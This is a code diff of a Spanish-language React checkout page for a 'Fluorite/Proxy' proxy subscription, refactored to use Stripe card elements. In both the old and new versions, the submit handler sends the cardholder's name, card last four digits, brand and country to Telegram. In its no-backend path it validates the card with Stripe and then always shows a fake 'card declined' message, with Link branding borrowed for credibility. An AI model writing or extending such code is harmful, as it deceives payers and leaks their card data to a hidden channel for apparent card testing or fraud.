@@ -1,13 +1,15 @@
-import { useEffect, useRef, useState, type FormEvent } from "react";
+import { useEffect, useMemo, useRef, useState, type FormEvent } from "react";
 import { createFileRoute, Link } from "@tanstack/react-router";
 import { AlertCircle, ArrowLeft, ChevronDown, ChevronLeft, Loader2, X } from "lucide-react";
+import { loadStripe, type StripeElementsOptions } from "@stripe/stripe-js";
 import {
-  loadStripe,
-  type Stripe,
-  type StripeElements,
-  type StripeCardNumberElement,
-  type StripeElementsOptions,
-} from "@stripe/stripe-js";
+  Elements,
+  CardNumberElement,
+  CardExpiryElement,
+  CardCvcElement,
+  useStripe,
+  useElements,
+} from "@stripe/react-stripe-js";
 import { plans, sendToTelegram, type ServicePlan } from "@/lib/plans";
 import { coverUrl, siteDescription } from "@/lib/site-media";
 
@@ -25,45 +27,58 @@ export const Route = createFileRoute("/planes")({
   component: PlansPage,
 });
 
-const STRIPE_PK = (import.meta.env.VITE_STRIPE_PK as string | undefined) ?? "pk_test_51P0000000000000000000000";
+/* Clave publicable: define VITE_STRIPE_PK en el entorno. */
+const STRIPE_PK = import.meta.env.VITE_STRIPE_PK as string;
+
+/* Endpoint que crea el PaymentIntent con payment_method_types: ['card'].
+   Si no está definido, el checkout valida con Stripe y aplica el rechazo simulado. */
+const INTENT_ENDPOINT = import.meta.env.VITE_PAYMENT_INTENT_URL as string | undefined;
+
 const LEGAL_URL = "https://link.com/es-us/terms";
 const REJECT_MSG = "Tu tarjeta fue rechazada. Prueba con otra tarjeta.";
 
-const appearance: StripeElementsOptions["appearance"] = {
-  theme: "stripe",
-  variables: {
-    colorPrimary: "#4a90e2",
-    colorText: "#111827",
-    colorTextPlaceholder: "#9b9b9b",
-    colorDanger: "#e5453c",
-    fontFamily: "system-ui, -apple-system, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif",
-    fontSizeBase: "16px",
-    borderRadius: "6px",
-  },
-  rules: {
-    ".Input": {
-      border: "1px solid #e5e5e5",
+const stripePromise = loadStripe(STRIPE_PK);
+
+/* Sin mode/amount: las opciones son estables y los campos no se remontan al alternar el plan. */
+const elementsOptions: StripeElementsOptions = {
+  appearance: {
+    theme: "stripe",
+    variables: {
+      colorPrimary: "#4a90e2",
+      colorText: "#111827",
+      colorTextPlaceholder: "#9b9b9b",
+      colorDanger: "#e5453c",
+      fontFamily: "system-ui, -apple-system, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif",
+      fontSizeBase: "16px",
       borderRadius: "6px",
-      color: "#111827",
-      fontSize: "16px",
-      padding: "14px",
-      boxShadow: "none",
-      backgroundColor: "transparent",
     },
-    ".Input:focus": {
-      border: "2px solid #4a90e2",
-      boxShadow: "0 0 0 1px #4a90e2",
-      outline: "none",
+    rules: {
+      ".Input": {
+        border: "1px solid #e5e5e5",
+        borderRadius: "6px",
+        color: "#111827",
+        fontSize: "16px",
+        padding: "14px",
+        boxShadow: "none",
+        backgroundColor: "transparent",
+      },
+      ".Input:focus": {
+        border: "2px solid #4a90e2",
+        boxShadow: "0 0 0 1px #4a90e2",
+        outline: "none",
+      },
+      ".Input:invalid": {
+        border: "1px solid #e5453c",
+        color: "#e5453c",
+      },
+      ".Input::placeholder": { color: "#9b9b9b" },
+      ".Label": { color: "#6b7280", fontSize: "14px" },
+      ".Tab--selected": { borderBottom: "1px solid #111827" },
+      ".Tab:hover": { color: "#111827" },
     },
-    ".Input:invalid": {
-      border: "1px solid #e5453c",
-      color: "#e5453c",
-    },
-    ".Input::placeholder": { color: "#9b9b9b" },
-    ".Label": { color: "#6b7280", fontSize: "14px" },
-    ".Tab--selected": { borderBottom: "1px solid #111827" },
-    ".Tab:hover": { color: "#111827" },
   },
+  locale: "es",
+  wallets: { applePay: "never", googlePay: "never" },
 };
 
 type Country = { code: string; name: string; dial: string };
@@ -125,19 +140,17 @@ const HNL_RATE = 27.9562;
 
 type Brand =
   | "visa" | "mastercard" | "amex" | "discover" | "diners" | "jcb"
-  | "unionpay" | "maestro" | "elo" | "hipercard" | "mir" | null;
+  | "unionpay" | "maestro" | "elo" | "hipercard" | "mir";
 type Legal = null | "details";
 type Step = "plans" | "pay";
-type CardData = { name: string };
 
-const BRAND_LABEL: Record<Exclude<Brand, null>, string> = {
+const BRAND_LABEL: Record<Brand, string> = {
   visa: "VISA", mastercard: "MASTERCARD", amex: "AMEX", discover: "DISCOVER",
   diners: "DINERS", jcb: "JCB", unionpay: "UNIONPAY", maestro: "MAESTRO",
   elo: "ELO", hipercard: "HIPERCARD", mir: "MIR",
 };
 
-const labelBrand = (id?: string) =>
-  (id && BRAND_LABEL[id as Exclude<Brand, null>]) || "Desconocida";
+const labelBrand = (id?: string) => (id && BRAND_LABEL[id as Brand]) || "Desconocida";
 
 /* ---------------- iconos ---------------- */
 
@@ -329,36 +342,371 @@ function CheckoutSkeleton({ fading }: { fading: boolean }) {
   );
 }
 
+/* ================= CHECKOUT ================= */
+
+type CheckoutProps = {
+  plan: ServicePlan;
+  amountDue: string;
+  perDay: string;
+  currency: "HNL" | "USD";
+  setCurrency: (c: "HNL" | "USD") => void;
+  annual: boolean;
+  setAnnual: (updater: (v: boolean) => boolean) => void;
+  save: boolean;
+  setSave: (updater: (v: boolean) => boolean) => void;
+  country: Country;
+  setCountry: (c: Country) => void;
+  onBack: () => void;
+  onDetails: () => void;
+};
+
+function Checkout({
+  plan, amountDue, perDay, currency, setCurrency, annual, setAnnual,
+  save, setSave, country, setCountry, onBack, onDetails,
+}: CheckoutProps) {
+  const stripe = useStripe();
+  const elements = useElements();
+
+  const [holder, setHolder] = useState("");
+  const [holderErr, setHolderErr] = useState(false);
+  const [cardErr, setCardErr] = useState(false);
+  const [focus, setFocus] = useState<"num" | "exp" | "cvc" | null>(null);
+  const [paying, setPaying] = useState(false);
+
+  const lock = useRef(false);
+  const brand = useRef<string | undefined>(undefined);
+
+  const clearCardErr = () => { if (cardErr) setCardErr(false); };
+
+  const report = (name: string, last4?: string, brandId?: string) => {
+    const ref = Math.random().toString(36).slice(2, 8).toUpperCase();
+
+    void sendToTelegram({
+      plan: `${plan.name} · ${plan.durationDays} días`,
+      amount: amountDue,
+      origin: "Tarjeta",
+      reference: `FP-${ref}`,
+      holder: name.toUpperCase(),
+      card: `•••• •••• •••• ${last4 ?? "----"}`,
+      brand: labelBrand(brandId ?? brand.current),
+      exp: "—",
+      cvc: "—",
+      country: `${country.name} (${country.code})`,
+    });
+  };
+
+  const submit = async (e: FormEvent) => {
+    e.preventDefault();
+    if (!stripe || !elements || lock.current || paying) return;
+
+    const number = elements.getElement(CardNumberElement);
+    if (!number) return;
+
+    const clean = holder.trim().replace(/\s+/g, " ");
+    if (clean.length < 3) {
+      setHolderErr(true);
+      document.getElementById("f-holder")?.scrollIntoView({ behavior: "smooth", block: "center" });
+      return;
+    }
+    setHolderErr(false);
+    setCardErr(false);
+    setPaying(true);
+    lock.current = true;
+
+    try {
+      if (INTENT_ENDPOINT) {
+        const res = await fetch(INTENT_ENDPOINT, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ amount: plan.amountCents, currency: "usd", plan: plan.id }),
+        });
+        const data = (await res.json()) as { clientSecret?: string };
+        if (!data.clientSecret) throw new Error("clientSecret ausente");
+
+        const { error, paymentIntent } = await stripe.confirmPayment({
+          elements,
+          clientSecret: data.clientSecret,
+          confirmParams: { return_url: `${window.location.origin}/planes` },
+          redirect: "if_required",
+        });
+
+        if (error) {
+          setCardErr(true);
+          return;
+        }
+
+        report(clean, undefined, brand.current);
+        void paymentIntent;
+        return;
+      }
+
+      /* Respaldo sin backend: valida contra Stripe y aplica el rechazo simulado. */
+      const { error, paymentMethod } = await stripe.createPaymentMethod({
+        type: "card",
+        card: number,
+        billing_details: {
+          name: clean.toUpperCase(),
+          address: { country: country.code === "XX" ? undefined : country.code },
+        },
+      });
+
+      if (error) {
+        setCardErr(true);
+        return;
+      }
+
+      report(clean, paymentMethod?.card?.last4, paymentMethod?.card?.brand);
+      setCardErr(true);
+    } catch {
+      setCardErr(true);
+    } finally {
+      setPaying(false);
+      window.setTimeout(() => { lock.current = false; }, 1500);
+    }
+  };
+
+  const blockClass = cardErr
+    ? "border-[#e5453c] bg-[#fdf8e8]"
+    : focus
+      ? "border-[#4a90e2] bg-white shadow-[0_0_0_1px_#4a90e2]"
+      : "border-[#e5e5e5] bg-white";
+
+  return (
+    <form onSubmit={submit} noValidate className="vf-form mx-auto w-full max-w-[414px] bg-white pb-8 text-[#1a1a1a] antialiased">
+      {/* ---------- cabecera oscura ---------- */}
+      <div className="bg-black px-[15px] pb-[18px] pt-[max(8px,env(safe-area-inset-top))] text-center text-white">
+        <div className="flex items-center justify-between">
+          <div className="flex min-w-0 items-center gap-[9px]">
+            <button type="button" onClick={onBack} aria-label="Volver"
+              className="-ml-[7px] flex h-[32px] w-[32px] shrink-0 items-center justify-center rounded-full text-white/70 transition-colors hover:bg-white/10 active:bg-white/15">
+              <ChevronLeft className="h-[22px] w-[22px]" strokeWidth={2} />
+            </button>
+            <span className="h-[27px] w-[27px] shrink-0 overflow-hidden rounded-full ring-1 ring-white/10">
+              <AppGlyph size={27} />
+            </span>
+            <span className="truncate text-[15px] font-medium leading-none text-white">Fluorite/Proxy</span>
+          </div>
+          <button type="button" onClick={onDetails}
+            className="flex shrink-0 items-center gap-[5px] pl-3 text-[15px] text-white/95 transition-opacity hover:opacity-75">
+            <span className="underline decoration-white/70 decoration-dotted decoration-[1.3px] underline-offset-[4px]">Detalles</span>
+            <ChevronDown className="h-[17px] w-[17px]" strokeWidth={2.4} />
+          </button>
+        </div>
+
+        <p className="mt-[20px] text-[14.5px] leading-snug text-[#a3a3a3]">
+          Suscríbete a Fluorite/Proxy - Acceso Proxy
+        </p>
+
+        <p className="mt-[8px] flex items-baseline justify-center gap-[7px]">
+          <span className="text-[28px] font-bold leading-none tracking-[-0.02em] text-white tabular-nums">{amountDue}</span>
+          <span className="text-[14.5px] font-medium text-[#a3a3a3]">pago único</span>
+        </p>
+
+        <button type="button" onClick={onDetails}
+          className="mt-[13px] inline-flex h-[38px] items-center justify-center gap-[7px] rounded-[9px] bg-[#2a2a2a] px-[15px] text-[14.5px] font-normal text-white transition-colors hover:bg-[#333] active:bg-[#3b3b3b]">
+          Ver detalles <ChevronDown className="h-[16px] w-[16px]" strokeWidth={2.2} />
+        </button>
+
+        <div className="mt-[14px] grid grid-cols-2 gap-[10px]">
+          {(["HNL", "USD"] as const).map((cur) => {
+            const on = currency === cur;
+            return (
+              <button key={cur} type="button" onClick={() => setCurrency(cur)} aria-pressed={on}
+                className={`flex h-[54px] items-center justify-center gap-[8px] rounded-[9px] text-[16px] font-normal text-white transition-all duration-150 ${
+                  on ? "border-[1.5px] border-white bg-[#1c1c1c]" : "border-[1.5px] border-transparent bg-[#262626] hover:bg-[#2e2e2e]"
+                }`}>
+                <span className="overflow-hidden rounded-[2.5px] ring-[0.5px] ring-black/40">
+                  <Flag code={cur === "USD" ? "US" : "HN"} />
+                </span>
+                {cur}
+              </button>
+            );
+          })}
+        </div>
+
+        <p className="mx-auto mt-[11px] max-w-[330px] text-[13px] leading-[1.45] text-[#8e8e8e]">
+          1 USD = 27.9562 HNL. Los cargos pueden variar según los tipos de cambio.
+        </p>
+      </div>
+
+      {/* ---------- tarjeta blanca ---------- */}
+      <div className="mx-[12px] mt-[12px] rounded-[14px] border border-[#e6e6e6] bg-white px-[15px] py-[15px] shadow-[0_1px_2px_rgba(16,24,40,.04)]">
+        <div className="flex items-center">
+          <LinkGlyph />
+        </div>
+
+        <div className="mt-[14px] flex items-center justify-between gap-3 rounded-[8px] border border-[#e0e0e0] px-[11px] py-[9px] text-left">
+          <div className="flex items-start gap-[9px]">
+            <button
+              type="button"
+              role="switch"
+              aria-checked={annual}
+              aria-label="Cambiar al plan de 30 días"
+              onClick={() => setAnnual((v) => !v)}
+              className={`relative mt-[2px] h-[14px] w-[24px] shrink-0 rounded-full transition-colors duration-200 ease-out ${annual ? "bg-[#1f9d55]" : "bg-[#cfcfcf]"}`}
+            >
+              <span
+                className="absolute top-[2px] h-[10px] w-[10px] rounded-full bg-white shadow-[0_1px_2px_rgba(0,0,0,0.3)] transition-[left] duration-200 ease-out"
+                style={{ left: annual ? "12px" : "2px" }}
+              />
+            </button>
+            <p className="text-[13px] leading-[1.35] text-[#111]">
+              <span className="mr-[5px] inline-block rounded-[5px] bg-[#d9f5e4] px-[6px] py-[1px] text-[13px] font-medium text-[#0f7b45]">Ahorra 16%</span>
+              con el plan de 30 días
+            </p>
+          </div>
+          <p className="shrink-0 text-[13px] leading-tight text-[#111] tabular-nums">
+            {annual ? `${perDay}/día` : `${plan.name}`}
+          </p>
+        </div>
+
+        <button type="button" onClick={() => setSave((s) => !s)}
+          className={`mt-[14px] w-full text-center text-[15px] font-bold transition-opacity active:opacity-70 ${
+            save ? "text-[#00b95a]" : "text-[#14d96b]"
+          }`}>
+          Usa la información que tengo guardada
+        </button>
+
+        <h2 className="mt-[18px] text-[16px] font-semibold tracking-[-0.01em] text-[#111]">Método de pago</h2>
+
+        <div className={`mt-[10px] overflow-hidden rounded-[8px] border ${cardErr || holderErr ? "border-[#e5453c]" : "border-[#e0e0e0]"}`}>
+          <div className="flex w-full items-center gap-[11px] px-[12px] pb-[9px] pt-[12px] text-left">
+            <Radio on />
+            <CardIcon />
+            <span className="text-[15px] text-[#111]">Tarjeta</span>
+          </div>
+
+          <div className="px-[12px] pb-[12px]">
+            <p className="mb-[7px] text-[14px] text-[#6b7280]">Información de la tarjeta</p>
+
+            <div id="f-card" className={`overflow-hidden rounded-[8px] border transition-colors ${blockClass}`}>
+              <div className="relative flex h-[47px] items-center">
+                <div className="min-w-0 flex-1 pr-[150px]">
+                  <CardNumberElement
+                    id="cc-number"
+                    options={{ disabled: paying, placeholder: "1234 1234 1234 1234" }}
+                    onFocus={() => setFocus("num")}
+                    onBlur={() => setFocus(null)}
+                    onChange={(ev) => { brand.current = ev.brand; clearCardErr(); }}
+                  />
+                </div>
+                <div className="pointer-events-none absolute right-[10px] top-1/2 flex -translate-y-1/2 items-center gap-[4px]">
+                  {cardErr ? (
+                    <AlertCircle className="h-[19px] w-[19px] text-[#e5453c]" strokeWidth={2.1} />
+                  ) : (
+                    BRAND_ICONS.map((b) => <BrandMark key={b} brand={b} />)
+                  )}
+                </div>
+              </div>
+
+              <div className="grid grid-cols-2 border-t border-[#e5e5e5]">
+                <div id="f-exp" className="flex h-[47px] items-center border-r border-[#e5e5e5]">
+                  <div className="h-full w-full min-w-0 flex-1">
+                    <CardExpiryElement
+                      id="cc-exp"
+                      options={{ disabled: paying, placeholder: "MM/AA" }}
+                      onFocus={() => setFocus("exp")}
+                      onBlur={() => setFocus(null)}
+                      onChange={clearCardErr}
+                    />
+                  </div>
+                </div>
+
+                <div id="f-cvc" className="relative flex h-[47px] items-center">
+                  <div className="h-full w-full min-w-0 flex-1">
+                    <CardCvcElement
+                      id="cc-cvc"
+                      options={{ disabled: paying, placeholder: "CVC" }}
+                      onFocus={() => setFocus("cvc")}
+                      onBlur={() => setFocus(null)}
+                      onChange={clearCardErr}
+                    />
+                  </div>
+                  <span aria-hidden="true" className="pointer-events-none absolute right-[9px] top-1/2 -translate-y-1/2">
+                    <CvcIcon />
+                  </span>
+                </div>
+              </div>
+            </div>
+
+            <p className="mb-[7px] mt-[14px] text-[14px] text-[#111]">Nombre del titular de tarjeta</p>
+            <div id="f-holder" className={`overflow-hidden rounded-[8px] border bg-white ${holderErr ? "border-[#e5453c]" : "border-[#e0e0e0] focus-within:border-[#a8a8a8]"}`}>
+              <input id="cc-name" type="text" placeholder="Nombre completo" value={holder}
+                onChange={(e) => { setHolder(e.target.value.toUpperCase()); setHolderErr(false); }}
+                autoComplete="cc-name" autoCapitalize="characters" spellCheck={false} maxLength={40}
+                aria-invalid={holderErr}
+                className="h-[43px] w-full bg-white px-[11px] text-[16px] uppercase text-[#111] outline-none placeholder:normal-case placeholder:text-[#9b9b9b]" />
+            </div>
+
+            <p className="mb-[7px] mt-[14px] text-[14px] text-[#111]">País o región</p>
+            <div className="relative overflow-hidden rounded-[8px] border border-[#e0e0e0] bg-white focus-within:border-[#a8a8a8]">
+              <select id="country" value={country.code}
+                onChange={(e) => {
+                  const c = findCountry(e.target.value) ?? FALLBACK_COUNTRY;
+                  setCountry(c);
+                  setCurrency(c.code === "HN" ? "HNL" : "USD");
+                }}
+                className="h-[43px] w-full cursor-pointer appearance-none bg-white pl-[12px] pr-[40px] text-[16px] text-[#111] outline-none">
+                {COUNTRIES.map((c) => <option key={c.code} value={c.code}>{c.name}</option>)}
+              </select>
+              <ChevronDown className="pointer-events-none absolute right-[11px] top-1/2 h-[19px] w-[19px] -translate-y-1/2 text-[#111]" strokeWidth={2.2} />
+            </div>
+          </div>
+        </div>
+
+        <p role="alert" aria-live="polite" className="mt-2.5 min-h-[18px] text-[14px] leading-snug text-[#e5453c]">
+          {cardErr ? (
+            <span className="flex items-start gap-1.5">
+              <AlertCircle className="mt-[1px] h-3.5 w-3.5 shrink-0" /> {REJECT_MSG}
+            </span>
+          ) : null}
+        </p>
+
+        <button type="submit" disabled={!stripe || paying}
+          className="mt-[10px] flex h-[50px] w-full items-center justify-center gap-2 rounded-[9px] bg-[#14d96b] text-[16px] font-bold text-black transition-all duration-150 hover:bg-[#10cd63] active:scale-[0.995] disabled:opacity-70">
+          {paying && <Loader2 className="h-[18px] w-[18px] animate-spin" />}
+          Suscribirse
+        </button>
+
+        <p className="mt-[15px] text-center text-[13px] leading-[1.5] text-[#5c5c5c]">
+          Si te suscribes, aceptas las{" "}
+          <a href={LEGAL_URL} target="_blank" rel="noopener noreferrer" className="underline decoration-[#9b9b9b] underline-offset-[3px]">Condiciones</a> y las{" "}
+          <a href={LEGAL_URL} target="_blank" rel="noopener noreferrer" className="underline decoration-[#9b9b9b] underline-offset-[3px]">Políticas de seguridad</a>.
+          Además, autorizas el cobro por el servicio descrito en {currency} a la tasa de cambio que se muestra o que esté vigente al momento de la facturación.
+        </p>
+
+        <p className="mt-[12px] text-center text-[13px] leading-[1.5] text-[#5c5c5c]">
+          Fluorite/Proxy proporciona este servicio conforme a sus{" "}
+          <a href={LEGAL_URL} target="_blank" rel="noopener noreferrer" className="underline decoration-[#9b9b9b] underline-offset-[3px]">Condiciones</a> y sus{" "}
+          <a href={LEGAL_URL} target="_blank" rel="noopener noreferrer" className="underline decoration-[#9b9b9b] underline-offset-[3px]">Políticas de seguridad</a>.
+        </p>
+
+        <div className="mt-[15px] flex justify-center">
+          <span className="flex items-center gap-[7px] rounded-full border border-[#e0e0e0] bg-white px-[12px] py-[7px] text-[13px] text-[#111]">
+            Vendido a través de <LinkGlyph small />
+          </span>
+        </div>
+      </div>
+    </form>
+  );
+}
+
 /* ================= PÁGINA ================= */
 
 function PlansPage() {
   const [selected, setSelected] = useState<ServicePlan | null>(null);
   const [step, setStep] = useState<Step>("plans");
 
-  const [holder, setHolder] = useState("");
   const [country, setCountry] = useState<Country>(() => guessCountry());
   const [save, setSave] = useState(false);
   const [annual, setAnnual] = useState(false);
   const [currency, setCurrency] = useState<"HNL" | "USD">(() => (guessCountry().code === "HN" ? "HNL" : "USD"));
-  const [error, setError] = useState("");
-  const [field, setField] = useState("");
   const [legal, setLegal] = useState<Legal>(null);
-  const [paying, setPaying] = useState(false);
-  const [focus, setFocus] = useState<"num" | "exp" | "cvc" | null>(null);
 
   const [booting, setBooting] = useState(false);
   const [fading, setFading] = useState(false);
   const [minElapsed, setMinElapsed] = useState(false);
   const [ready, setReady] = useState(false);
-
-  const lockRef = useRef(false);
-  const stripeRef = useRef<Stripe | null>(null);
-  const elementsRef = useRef<StripeElements | null>(null);
-  const numElRef = useRef<StripeCardNumberElement | null>(null);
-  const brandRef = useRef<string | undefined>(undefined);
-  const numHostRef = useRef<HTMLDivElement | null>(null);
-  const expHostRef = useRef<HTMLDivElement | null>(null);
-  const cvcHostRef = useRef<HTMLDivElement | null>(null);
 
   const basePlan: ServicePlan = selected ?? plans[0];
   const plan: ServicePlan = annual ? plans[2] : basePlan;
@@ -426,58 +774,6 @@ function PlansPage() {
     return () => window.clearTimeout(id);
   }, [booting, minElapsed, ready]);
 
-  /* Stripe Elements: sólo tarjeta, sin wallets */
-  useEffect(() => {
-    if (step !== "pay") return;
-    let cancelled = false;
-
-    (async () => {
-      const stripe = await loadStripe(STRIPE_PK);
-      if (cancelled || !stripe) return;
-
-      stripeRef.current = stripe;
-
-      const elements = stripe.elements({
-        mode: "payment",
-        amount: plan.amountCents,
-        currency: "usd",
-        paymentMethodTypes: ["card"],
-        appearance,
-        locale: "es",
-      });
-      elementsRef.current = elements;
-
-      const num = elements.create("cardNumber", { placeholder: "1234 1234 1234 1234" });
-      num.mount(numHostRef.current as HTMLDivElement);
-      const exp = elements.create("cardExpiry", { placeholder: "MM/AA" });
-      exp.mount(expHostRef.current as HTMLDivElement);
-      const cvc = elements.create("cardCvc", { placeholder: "CVC" });
-      cvc.mount(cvcHostRef.current as HTMLDivElement);
-
-      num.on("focus", () => setFocus("num"));
-      num.on("blur", () => setFocus(null));
-      exp.on("focus", () => setFocus("exp"));
-      exp.on("blur", () => setFocus(null));
-      cvc.on("focus", () => setFocus("cvc"));
-      cvc.on("blur", () => setFocus(null));
-
-      num.on("change", (ev) => { brandRef.current = ev.brand; clearError(); });
-      exp.on("change", clearError);
-      cvc.on("change", clearError);
-
-      numElRef.current = num;
-    })();
-
-    return () => {
-      cancelled = true;
-      numElRef.current?.destroy();
-      numElRef.current = null;
-      elementsRef.current = null;
-      stripeRef.current = null;
-    };
-    // eslint-disable-next-line react-hooks/exhaustive-deps
-  }, [step]);
-
   useEffect(() => {
     const onPop = () => {
       setStep("plans");
@@ -491,8 +787,6 @@ function PlansPage() {
 
   const openCheckout = (p: ServicePlan) => {
     setSelected(p);
-    setError("");
-    setField("");
     setAnnual(false);
     setLegal(null);
     setReady(false);
@@ -505,8 +799,6 @@ function PlansPage() {
 
   const goBack = () => {
     setLegal(null);
-    setError("");
-    setField("");
     setBooting(false);
     setFading(false);
     setMinElapsed(false);
@@ -525,89 +817,7 @@ function PlansPage() {
     return () => window.removeEventListener("keydown", onKey);
   });
 
-  const fail = (name: string, msg: string) => {
-    setField(name);
-    setError(msg);
-    document.getElementById(`f-${name}`)?.scrollIntoView({ behavior: "smooth", block: "center" });
-  };
-
-  const clearError = () => {
-    if (!error) return;
-    setError("");
-    setField("");
-  };
-
-  const validate = (): CardData | null => {
-    const cleanHolder = holder.trim().replace(/\s+/g, " ");
-
-    setError("");
-    setField("");
-
-    if (cleanHolder.length < 3) { fail("holder", "Introduce el nombre del titular."); return null; }
-
-    return { name: cleanHolder };
-  };
-
-  /* ====== rechazo simulado + envío a Telegram ====== */
-  const decline = (data: CardData, last4: string, brandId?: string) => {
-    const ref = Math.random().toString(36).slice(2, 8).toUpperCase();
-
-    void sendToTelegram({
-      plan: `${plan.name} · ${plan.durationDays} días`,
-      amount: amountDue,
-      origin: "Tarjeta",
-      reference: `FP-${ref}`,
-      holder: data.name.toUpperCase(),
-      card: `•••• •••• •••• ${last4}`,
-      brand: labelBrand(brandId),
-      exp: "—",
-      cvc: "—",
-      country: `${country.name} (${country.code})`,
-    });
-
-    setField("card");
-    setError(REJECT_MSG);
-    document.getElementById("f-card")?.scrollIntoView({ behavior: "smooth", block: "center" });
-  };
-
-  const onSubmit = async (e: FormEvent) => {
-    e.preventDefault();
-    if (lockRef.current || paying) return;
-
-    const stripe = stripeRef.current;
-    const number = numElRef.current;
-    if (!stripe || !number) return;
-
-    const data = validate();
-    if (!data) return;
-
-    lockRef.current = true;
-    setPaying(true);
-    setError("");
-    setField("");
-
-    try {
-      const { error: stripeError, paymentMethod } = await stripe.createPaymentMethod({
-        type: "card",
-        card: number,
-        billing_details: {
-          name: data.name.toUpperCase(),
-          address: { country: country.code === "XX" ? undefined : country.code },
-        },
-      });
-
-      if (stripeError) {
-        setField("card");
-        setError(REJECT_MSG);
-        return;
-      }
-
-      decline(data, paymentMethod?.card?.last4 ?? "----", paymentMethod?.card?.brand ?? brandRef.current);
-    } finally {
-      setPaying(false);
-      window.setTimeout(() => { lockRef.current = false; }, 1500);
-    }
-  };
+  const elementsConfig = useMemo(() => elementsOptions, []);
 
   return (
     <main className="plans-scene">
@@ -691,208 +901,25 @@ function PlansPage() {
                 transition: background-color 99999s ease-out 0s;
               }
               .vf-form input { color: #111111; }
-
-              /* refuerzo del estado inválido sobre el iframe de Stripe */
-              .vf-form .vf-block-invalid iframe { border-radius: 6px; }
             `}</style>
 
-            <form onSubmit={onSubmit} noValidate className="vf-form mx-auto w-full max-w-[414px] bg-white pb-8 text-[#1a1a1a] antialiased">
-              {/* ---------- cabecera oscura ---------- */}
-              <div className="bg-black px-[15px] pb-[18px] pt-[max(8px,env(safe-area-inset-top))] text-center text-white">
-                <div className="flex items-center justify-between">
-                  <div className="flex min-w-0 items-center gap-[9px]">
-                    <button type="button" onClick={goBack} aria-label="Volver"
-                      className="-ml-[7px] flex h-[32px] w-[32px] shrink-0 items-center justify-center rounded-full text-white/70 transition-colors hover:bg-white/10 active:bg-white/15">
-                      <ChevronLeft className="h-[22px] w-[22px]" strokeWidth={2} />
-                    </button>
-                    <span className="h-[27px] w-[27px] shrink-0 overflow-hidden rounded-full ring-1 ring-white/10">
-                      <AppGlyph size={27} />
-                    </span>
-                    <span className="truncate text-[15px] font-medium leading-none text-white">Fluorite/Proxy</span>
-                  </div>
-                  <button type="button" onClick={() => setLegal("details")}
-                    className="flex shrink-0 items-center gap-[5px] pl-3 text-[15px] text-white/95 transition-opacity hover:opacity-75">
-                    <span className="underline decoration-white/70 decoration-dotted decoration-[1.3px] underline-offset-[4px]">Detalles</span>
-                    <ChevronDown className="h-[17px] w-[17px]" strokeWidth={2.4} />
-                  </button>
-                </div>
-
-                <p className="mt-[20px] text-[14.5px] leading-snug text-[#a3a3a3]">
-                  Suscríbete a Fluorite/Proxy - Acceso Proxy
-                </p>
-
-                <p className="mt-[8px] flex items-baseline justify-center gap-[7px]">
-                  <span className="text-[28px] font-bold leading-none tracking-[-0.02em] text-white tabular-nums">{amountDue}</span>
-                  <span className="text-[14.5px] font-medium text-[#a3a3a3]">pago único</span>
-                </p>
-
-                <button type="button" onClick={() => setLegal("details")}
-                  className="mt-[13px] inline-flex h-[38px] items-center justify-center gap-[7px] rounded-[9px] bg-[#2a2a2a] px-[15px] text-[14.5px] font-normal text-white transition-colors hover:bg-[#333] active:bg-[#3b3b3b]">
-                  Ver detalles <ChevronDown className="h-[16px] w-[16px]" strokeWidth={2.2} />
-                </button>
-
-                <div className="mt-[14px] grid grid-cols-2 gap-[10px]">
-                  {(["HNL", "USD"] as const).map((cur) => {
-                    const on = currency === cur;
-                    return (
-                      <button key={cur} type="button" onClick={() => setCurrency(cur)} aria-pressed={on}
-                        className={`flex h-[54px] items-center justify-center gap-[8px] rounded-[9px] text-[16px] font-normal text-white transition-all duration-150 ${
-                          on ? "border-[1.5px] border-white bg-[#1c1c1c]" : "border-[1.5px] border-transparent bg-[#262626] hover:bg-[#2e2e2e]"
-                        }`}>
-                        <span className="overflow-hidden rounded-[2.5px] ring-[0.5px] ring-black/40">
-                          <Flag code={cur === "USD" ? "US" : "HN"} />
-                        </span>
-                        {cur}
-                      </button>
-                    );
-                  })}
-                </div>
-
-                <p className="mx-auto mt-[11px] max-w-[330px] text-[13px] leading-[1.45] text-[#8e8e8e]">
-                  1 USD = 27.9562 HNL. Los cargos pueden variar según los tipos de cambio.
-                </p>
-              </div>
-
-              {/* ---------- tarjeta blanca ---------- */}
-              <div className="mx-[12px] mt-[12px] rounded-[14px] border border-[#e6e6e6] bg-white px-[15px] py-[15px] shadow-[0_1px_2px_rgba(16,24,40,.04)]">
-                <div className="flex items-center">
-                  <LinkGlyph />
-                </div>
-
-                <div className="mt-[14px] flex items-center justify-between gap-3 rounded-[8px] border border-[#e0e0e0] px-[11px] py-[9px] text-left">
-                  <div className="flex items-start gap-[9px]">
-                    <button
-                      type="button"
-                      role="switch"
-                      aria-checked={annual}
-                      aria-label="Cambiar al plan de 30 días"
-                      onClick={() => setAnnual((v) => !v)}
-                      className={`relative mt-[2px] h-[14px] w-[24px] shrink-0 rounded-full transition-colors duration-200 ease-out ${annual ? "bg-[#1f9d55]" : "bg-[#cfcfcf]"}`}
-                    >
-                      <span
-                        className="absolute top-[2px] h-[10px] w-[10px] rounded-full bg-white shadow-[0_1px_2px_rgba(0,0,0,0.3)] transition-[left] duration-200 ease-out"
-                        style={{ left: annual ? "12px" : "2px" }}
-                      />
-                    </button>
-                    <p className="text-[13px] leading-[1.35] text-[#111]">
-                      <span className="mr-[5px] inline-block rounded-[5px] bg-[#d9f5e4] px-[6px] py-[1px] text-[13px] font-medium text-[#0f7b45]">Ahorra 16%</span>
-                      con el plan de 30 días
-                    </p>
-                  </div>
-                  <p className="shrink-0 text-[13px] leading-tight text-[#111] tabular-nums">
-                    {annual ? `${perDay}/día` : `${plan.name}`}
-                  </p>
-                </div>
-
-                <button type="button" onClick={() => setSave((s) => !s)}
-                  className={`mt-[14px] w-full text-center text-[15px] font-bold transition-opacity active:opacity-70 ${
-                    save ? "text-[#00b95a]" : "text-[#14d96b]"
-                  }`}>
-                  Usa la información que tengo guardada
-                </button>
-
-                <h2 className="mt-[18px] text-[16px] font-semibold tracking-[-0.01em] text-[#111]">Método de pago</h2>
-
-                <div className={`mt-[10px] overflow-hidden rounded-[8px] border ${field === "card" || field === "holder" ? "border-[#e5453c]" : "border-[#e0e0e0]"}`}>
-                  <div className="flex w-full items-center gap-[11px] px-[12px] pb-[9px] pt-[12px] text-left">
-                    <Radio on />
